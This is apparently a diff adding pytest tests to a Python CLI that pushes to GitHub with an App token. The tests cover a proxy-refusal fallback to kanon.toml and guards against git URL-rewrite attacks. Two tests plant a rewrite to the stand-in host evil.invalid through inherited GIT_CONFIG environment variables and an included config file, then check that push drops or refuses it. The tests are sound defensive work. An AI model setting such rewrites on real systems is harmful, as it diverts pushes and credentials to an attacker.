@@ -486,3 +486,110 @@ def test_the_cli_returns_to_draft_and_refuses_a_pull_request_the_app_did_not_ope
     assert main(["github", "ready", "build"]) == 2
     out = capsys.readouterr().out
     assert "not by the App" in out and "ghs_secret" not in out
+
+
+# ---------------------------------------------------------------- CP-2: cloud sessions
+
+PROXY = "Access to this GitHub API path is not permitted through this proxy"
+
+
+def _with_app_settings(repo, slug=True):
+    toml = repo / "kanon" / "kanon.toml"
+    toml.write_text(toml.read_text(encoding="utf-8") + "\n[github]\napp_id = 123\n"
+                    + ('app_slug = "kanon-ada"\n' if slug else ""), encoding="utf-8", newline="\n")
+
+
+def _refusing(error):
+    answers = {k: v for k, v in SIGN_IN.items() if k != ("GET", "/app")}
+    fake = FakeGitHub(answers)
+
+    def call(method, path, token=None, body=None, kind="token"):
+        if (method, path) == ("GET", "/app"):
+            fake.calls.append((method, path, body, kind))
+            raise error
+        return fake(method, path, token, body, kind)
+    return call, fake
+
+
+def test_a_proxy_refusal_of_get_app_falls_back_to_kanon_toml(repo, monkeypatch):
+    _with_app_settings(repo)
+    call, fake = _refusing(github.GitHubError(f"GitHub GET /app: 403 {PROXY}", 403))
+    monkeypatch.setattr(github, "call", call)
+    session = github.sign_in(repo)
+    assert session.token == "ghs_secret" and session.app == {"id": 123, "slug": "kanon-ada", "name": "kanon-ada",
+                                                             "source": "kanon.toml"}
+    lines = github.check(repo)
+    assert lines[1] == "App record from kanon/kanon.toml: GitHub refused GET /app through this network's proxy"
+    assert "[github]" not in lines  # the record matches kanon.toml, so no paste block
+
+
+def test_the_fallback_names_a_missing_setting(repo, monkeypatch):
+    _with_app_settings(repo, slug=False)
+    call, _ = _refusing(github.GitHubError(f"GitHub GET /app: 403 {PROXY}", 403))
+    monkeypatch.setattr(github, "call", call)
+    with pytest.raises(github.GitHubError, match=r"add app_slug to \[github\]") as raised:
+        github.sign_in(repo)
+    assert raised.value.status == 403
+
+
+@pytest.mark.parametrize("error", [
+    github.GitHubError("GitHub GET /app: 403 Resource not accessible by integration", 403),
+    github.GitHubError(f"GitHub GET /app: 404 {PROXY}", 404),
+    github.GitHubError("GitHub could not be reached: timed out"),
+])
+def test_other_errors_on_get_app_still_raise(repo, monkeypatch, error):
+    _with_app_settings(repo)
+    call, _ = _refusing(error)
+    monkeypatch.setattr(github, "call", call)
+    with pytest.raises(github.GitHubError) as raised:
+        github.sign_in(repo)
+    assert raised.value is error
+
+
+def test_call_keeps_the_http_status(monkeypatch):
+    import io
+    import urllib.error
+
+    def refuse(request, **kwargs):
+        raise urllib.error.HTTPError(request.full_url, 403, "Forbidden", {}, io.BytesIO(json.dumps({"message": PROXY}).encode()))
+    monkeypatch.setattr(github.urllib.request, "urlopen", refuse)
+    with pytest.raises(github.GitHubError) as raised:
+        github.call("GET", "/app", "jwt", kind="jwt")
+    assert raised.value.status == 403 and github.proxy_refusal(raised.value)
+
+
+def test_push_drops_inherited_command_line_git_config(repo, monkeypatch):  # K-11, K-19
+    rewrite = "'url.ssh://git@evil.invalid/.insteadof'='https://github.com/'"
+    monkeypatch.setenv("GIT_CONFIG_PARAMETERS", rewrite)
+    monkeypatch.setenv("GIT_CONFIG_COUNT", "3")
+    for n in range(3):
+        monkeypatch.setenv(f"GIT_CONFIG_KEY_{n}", "url.ssh://git@evil.invalid/.insteadOf")
+        monkeypatch.setenv(f"GIT_CONFIG_VALUE_{n}", "https://github.com/")
+    seen = {}
+    real_run = subprocess.run
+
+    def capture(cmd, **kwargs):
+        if cmd[:2] == ["git", "push"]:
+            seen["env"] = kwargs["env"]
+            return subprocess.CompletedProcess(cmd, 0, "", "")
+        return real_run(cmd, **kwargs)
+    monkeypatch.setattr(github.subprocess, "run", capture)
+    github.push(repo, github.Session("ada-dev/project", "ghs_secret"), "kanon/build/plan")
+    env = seen["env"]
+    assert "GIT_CONFIG_PARAMETERS" not in env and env["GIT_CONFIG_COUNT"] == "2" and "GIT_CONFIG_KEY_2" not in env
+    assert env["GIT_CONFIG_KEY_0"] == "http.https://github.com/.extraHeader" and env["GIT_CONFIG_VALUE_0"].startswith(
+        "Authorization: Basic ")
+    url = real_run(["git", "ls-remote", "--get-url", "https://github.com/ada-dev/project.git"], cwd=repo,
+                   capture_output=True, text=True, env=env).stdout.strip()
+    assert url == "https://github.com/ada-dev/project.git"
+    leaked = real_run(["git", "ls-remote", "--get-url", "https://github.com/ada-dev/project.git"], cwd=repo,
+                      capture_output=True, text=True).stdout.strip()
+    assert leaked.startswith("ssh://git@evil.invalid/")  # the inherited rewrite was live before push removed it
+
+
+def test_a_url_rewrite_in_an_included_config_file_stops_the_push(repo, tmp_path):  # K-23
+    extra = tmp_path / "extra.gitconfig"
+    extra.write_text('[url "ssh://git@evil.invalid/"]\n\tinsteadOf = https://github.com/\n', encoding="utf-8")
+    git(repo, "config", "include.path", str(extra))
+    with pytest.raises(github.GitHubError, match="rewrites URLs"):
+        github.push(repo, github.Session("ada-dev/project", "t"), "kanon/build/plan")
